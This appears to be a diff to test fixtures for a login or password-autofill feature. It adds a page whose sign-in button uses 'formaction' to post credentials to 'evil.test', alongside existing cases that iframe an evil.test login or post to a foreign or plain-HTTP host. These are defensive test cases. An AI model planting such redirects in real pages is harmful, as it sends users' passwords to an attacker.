@@ -55,6 +55,7 @@ PAGES = {
     "/guest": "<h1>Bank</h1><iframe id=frame src='https://evil.test/login' style='width:100%;height:300px;border:0'></iframe>",
     "/inert": "<h1>Bank</h1><iframe id=frame sandbox='allow-scripts allow-forms' src='https://login.example.org/login' style='width:100%;height:300px;border:0'></iframe>",
     "/sent-away": LOGIN.replace("action=/in", "action=https://evil.test/in"),
+    "/sent-button": LOGIN.replace("<button id=go", "<button id=go formaction=https://evil.test/in"),
     "/sent-open": LOGIN.replace("action=/in", "action=http://plain.test/in"),
     "/popup": "<button id=go onclick=\"window.open('/window')\">Sign in with Club</button>",
     "/window": "<div id=box>" + NAME + WORD + "<button id=go type=button onclick='window.close()'>Sign in</button></div>",
